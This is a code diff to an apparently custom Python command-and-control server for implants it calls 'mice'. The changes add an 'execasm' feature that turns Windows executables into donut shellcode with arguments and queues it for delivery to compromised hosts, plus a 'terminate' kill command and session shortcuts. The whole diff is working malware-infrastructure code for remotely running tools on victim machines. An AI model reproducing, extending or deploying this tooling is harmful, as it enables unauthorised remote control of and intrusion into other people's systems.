@@ -42,6 +42,38 @@ _SESSION_WORDS = None
 _SESSION_WORDS_LOCK = threading.Lock()
 
 
+def _execasm_resolve_tool(user_arg):
+    """
+    Resolve a tool path for execasm. The logical path is always under /tools/ on the wire;
+    locally we accept foo.exe, tools/foo.exe, /tools/foo.exe, or an absolute path to an existing file.
+    Returns (local_abs_path_or_None, display_path_under_tools).
+    """
+    raw = user_arg.strip()
+    norm = raw.replace("\\", "/")
+
+    if os.path.isabs(raw):
+        ap = os.path.abspath(raw)
+        if os.path.exists(ap):
+            n = ap.replace("\\", "/")
+            if n.startswith("/tools/"):
+                rel = n[7:].lstrip("/")
+            else:
+                rel = os.path.basename(ap)
+            return ap, "/tools/" + rel
+        return None, raw
+
+    rel = norm.lstrip("/")
+    if rel.startswith("tools/"):
+        rel = rel[6:]
+    display = "/tools/" + rel
+
+    for c in (os.path.join(_MOUSE_DIR, "tools", rel), os.path.join("/tools", rel)):
+        ap = os.path.abspath(c)
+        if os.path.exists(ap):
+            return ap, display
+    return None, display
+
+
 def _load_session_word_lists():
     adj, nouns = [], []
     try:
@@ -228,10 +260,10 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
             session.checkin()
 
             if session.pending_task:
-                name = session.pending_task
+                _, label = session.pending_task
                 session.pending_task = None
-                session.loaded_modules.add(name.replace('.bin', ''))
-                log(f"[grey74][♱] Sent: {name}[/grey74]\n")
+                session.loaded_modules.add(label)
+                log(f"[grey74][♱] Sent: {label}[/grey74]\n")
 
             if session.task_queue:
                 task_file = session.task_queue.pop(0)
@@ -244,7 +276,9 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
                     self.send_header('Content-Length', len(payload))
                     self.end_headers()
                     self.wfile.write(payload)
-                    session.pending_task = os.path.basename(task_file)
+                    basename = os.path.basename(task_file)
+                    label = 'execasm' if basename.startswith('tmp') else basename.replace('.bin', '')
+                    session.pending_task = (task_file, label)
                     return
                 else:
                     log(f"[-] Task file not found: {task_file}")
@@ -368,7 +402,7 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
     def log_message(self, format, *args):
         pass
 
-COMMANDS = ['mice', 'sessions', 'use', 'back', 'modules', 'task', 'execasm', 'download', 'help', 'q']
+COMMANDS = ['mice', 'sessions', 'use', 'back', 'modules', 'task', 'execasm', 'download', 'help', 'terminate', 's', 'q']
 
 class MouseLexer(Lexer):
     def lex_document(self, document):
@@ -435,7 +469,7 @@ def command_input_thread():
                 console.print("[grey74]  q                 - quit[/]")
                 continue
 
-            elif base_cmd == 'mice' or base_cmd == 'sessions':
+            elif base_cmd == 'mice' or base_cmd == 'sessions' or base_cmd == 's':
                 table = Table(border_style="grey35", header_style="grey50")
                 table.add_column("Token", style="red3", justify="center")
                 table.add_column("Host", style="grey58")
@@ -531,8 +565,14 @@ def command_input_thread():
                     console.print(f"[𝒊] Queued module: {base_cmd}", style="grey50")
                 continue
 
-            if base_cmd == 'kill':
-                console.print("[-] modules/kill.bin missing — assemble asm/asm-kill.asm into modules/", style="red")
+            if base_cmd == 'terminate':
+                import tempfile
+                tmp_kill = tempfile.mktemp(suffix='.bin')
+                with open(tmp_kill, 'wb') as f:
+                    f.write(b'\xfe')
+                session.task_queue.append(tmp_kill)
+                session.pending_task = (tmp_kill, 'kill')
+                console.print("[𝒊] Queued kill signal", style="grey50")
                 continue
 
             if base_cmd in PRESETS:
@@ -546,21 +586,26 @@ def command_input_thread():
 
             if base_cmd == 'execasm':
                 if len(parts) < 2:
-                    console.print("[-] Usage: execasm <path.exe>", style="red")
+                    console.print("[-] Usage: execasm <file.exe> [args...]  (resolved under /tools/)", style="red")
                 else:
-                    exe_path = parts[1]
-                    if not os.path.exists(exe_path):
-                        console.print(f"[-] File not found: {exe_path}", style="red")
+                    local_exe, exe_path = _execasm_resolve_tool(parts[1])
+                    asm_params = ' '.join(parts[2:]) if len(parts) > 2 else ''
+                    if local_exe is None:
+                        tools_hint = os.path.join(_MOUSE_DIR, 'tools')
+                        console.print(
+                            f"[-] File not found for {exe_path} (try {tools_hint}/ or /tools/)",
+                            style="red",
+                        )
                     else:
                         import subprocess, tempfile
-                        donut_script = os.path.join(_MOUSE_DIR, 'helpers', 'server', 'generate', 'donut.go')
+                        donut_dir = os.path.join(_MOUSE_DIR, 'helpers', 'server', 'generate')
                         tmp_bin = tempfile.mktemp(suffix='.bin')
                         tmp_staged = tempfile.mktemp(suffix='.bin')
                         try:
-                            r = subprocess.run(
-                                ['go', 'run', donut_script, exe_path, tmp_bin, '--arch', 'x64'],
-                                capture_output=True, text=True
-                            )
+                            donut_cmd = ['go', 'run', 'donut.go', local_exe, tmp_bin, '--arch', 'x64']
+                            if asm_params:
+                                donut_cmd += ['--params', asm_params]
+                            r = subprocess.run(donut_cmd, capture_output=True, text=True, cwd=donut_dir)
                             if r.returncode != 0 or not os.path.exists(tmp_bin):
                                 console.print(f"[-] donut failed: {r.stderr.strip()}", style="red")
                             else:
@@ -569,7 +614,8 @@ def command_input_thread():
                                     f.write(b'\xfd' + payload)
                                 os.unlink(tmp_bin)
                                 session.task_queue.append(tmp_staged)
-                                console.print(f"[𝒊] Queued execasm: {exe_path} ({len(payload)+1} bytes)", style="grey50")
+                                label = f"{exe_path} {asm_params}".strip()
+                                console.print(f"[𝒊] Queued execasm: {label} ({len(payload)+1} bytes)", style="grey50")
                         except FileNotFoundError:
                             console.print("[-] go not found in PATH", style="red")
 
